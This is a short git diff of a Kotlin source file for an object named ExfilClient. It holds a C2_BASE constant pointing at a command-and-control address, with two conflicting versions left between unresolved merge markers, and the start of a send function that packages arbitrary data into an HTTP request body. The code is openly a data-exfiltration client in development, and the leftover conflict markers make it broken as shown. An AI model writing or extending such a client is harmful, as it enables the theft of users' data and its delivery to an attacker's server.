@@ -7,7 +7,11 @@ import org.json.JSONObject
 
 object ExfilClient {
     private val client = OkHttpClient()
+<<<<<<< HEAD
     private const val C2_BASE = "http://192.168.1.3:4444"
+=======
+    private const val C2_BASE = "http://10.0.0.5:8080"
+>>>>>>> 0f58d4c (fix 8)
 
     fun send(data: String) {
         val body = data.toRequestBody("text/plain".toMediaType())
